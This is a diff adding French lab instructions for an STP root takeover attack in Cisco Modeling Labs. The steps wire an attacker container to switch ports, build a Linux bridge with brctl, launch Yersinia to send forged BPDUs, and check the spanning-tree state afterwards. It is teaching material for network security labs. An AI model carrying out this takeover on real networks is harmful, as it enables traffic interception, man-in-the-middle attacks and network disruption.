@@ -22,3 +22,54 @@ L’attaquant peut alors :
 - Sniffer du trafic
 - Réaliser une attaque **Man‑in‑the‑Middle**
 - Perturber le réseau
+
+
+
+Étapes pour réaliser l’attaque STP Root Takeover (Root Claiming)
+1. Vérifier l’état initial du spanning-tree
+
+Sur SW-01 et SW-02, afficher la topologie STP :
+
+
+2. Connecter le conteneur RED-01 au switch
+
+Dans Cisco Modeling Labs (CML) :
+
+connecter ens3 et ens4 du conteneur RED-01 aux ports du switch
+
+exemple : ens3 → G0/2 sur SW-02
+
+RED-01 pourra alors envoyer des BPDUs falsifiés.
+
+
+
+3. Créer un bridge logiciel sur RED-01
+
+Créer le switch logiciel :
+
+sudo brctl addbr br0
+sudo brctl addif br0 ens3
+sudo brctl addif br0 ens4
+
+
+Activer les interfaces :
+sudo ip link set dev ens3 up
+sudo ip link set dev ens4 up
+sudo ip link set dev br0 up
+
+(Optionnel) Ajouter une IP au bridge :
+sudo ip addr add 10.10.1.11/24 dev br0
+
+
+4. Lancer l’attaque STP avec Yersinia
+
+sudo yersinia -G
+
+
+5. Vérifier l’effet de l’attaque
+
+Sur SW-01 et SW-02 :
+
+show spanning-tree
+
+
